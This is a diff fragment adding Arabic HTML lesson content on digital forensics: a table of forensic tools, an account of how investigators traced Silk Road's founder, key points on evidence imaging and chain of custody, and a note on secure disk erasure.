+          <thead><tr><th>الأداة</th><th>الاستخدام</th><th>نوعها</th></tr></thead>
+          <tbody>
+            <tr><td><strong>Autopsy</strong></td><td>تحليل الأقراص والملفات المحذوفة</td><td>مجانية ومفتوحة</td></tr>
+            <tr><td><strong>Volatility</strong></td><td>تحليل ذاكرة RAM</td><td>مجانية ومفتوحة</td></tr>
+            <tr><td><strong>Wireshark</strong></td><td>تحليل حركة الشبكة (Packets)</td><td>مجانية ومفتوحة</td></tr>
+            <tr><td><strong>Cellebrite UFED</strong></td><td>استخراج بيانات الهواتف</td><td>تجارية (تستخدمها الشرطة)</td></tr>
+            <tr><td><strong>EnCase / FTK</strong></td><td>تحليل شامل للأدلة الرقمية</td><td>تجارية (محاكم)</td></tr>
+            <tr><td><strong>VirusTotal</strong></td><td>تحليل الملفات المشبوهة online</td><td>مجانية (Google)</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <div class="content-block story-block">
+        <h3>📖 قصة حقيقية — كيف قبض FBI على مؤسس Silk Road</h3>
+        <p><strong>Silk Road</strong> كان أكبر سوق مخدرات على الإنترنت المظلم (Dark Web)، يعمل بـ Bitcoin وTor. اعتقد مؤسسه Ross Ulbricht أنه مجهول تماماً. لكن المحققين استخدموا الطب الشرعي الرقمي لتتبعه:</p>
+        <ul style="margin-right:1.5rem;line-height:2">
+          <li>وجدوا منشوراً قديماً له على الإنترنت يستخدم فيه اسمه الحقيقي</li>
+          <li>تتبعوا معاملات Bitcoin (رغم تصميمها للخصوصية، تبقى كل معاملة مسجّلة للأبد)</li>
+          <li>عند اعتقاله في مكتبة عامة، استولوا على حاسوبه مفتوحاً فلم تُمسح الـ RAM</li>
+        </ul>
+        <p>صدر بحقه حكم بالسجن المؤبد عام 2015. الدرس: حتى في الظلام الرقمي، تبقى آثار رقمية.</p>
+      </div>
+
+      <div class="content-block keypoints-block">
+        <h3>✅ النقاط الأساسية</h3>
+        <ul>
+          <li>الطب الشرعي الرقمي يجمع الأدلة من الأجهزة بطريقة قانونية مقبولة أمام المحاكم</li>
+          <li>أول خطوة: إنشاء Forensic Image (نسخة بت-بت) وحساب الـ Hash للتحقق</li>
+          <li>Chain of Custody: سجل كل من لمس الدليل — انكساره يُبطل الدليل</li>
+          <li>RAM متطايرة — يجب التقاطها قبل إيقاف الجهاز</li>
+          <li>Faraday Bag لعزل الهاتف عن الشبكة ومنع المسح عن بُعد</li>
+          <li>أدوات مجانية مثل Autopsy وVolatility وWireshark تُستخدم عالمياً</li>
+        </ul>
+      </div>
+
+      <div class="content-block didyouknow-block">
+        <h3>💡 هل تعلم؟</h3>
+        <p>حتى الملفات "المحذوفة" لا تُمسح فوراً من القرص الصلب — الكمبيوتر فقط يُعلّم المساحة كـ "متاحة للكتابة". حتى تُكتب بيانات جديدة فوقها، يمكن استعادتها بأدوات مثل Autopsy أو Recuva. لهذا عند التخلص من جهاز قديم، يجب <strong>المسح الآمن</strong> (Secure Erase) أو التدمير المادي للقرص لضمان عدم استعادة بياناتك الشخصية.</p>
       </div>
     </div>
 
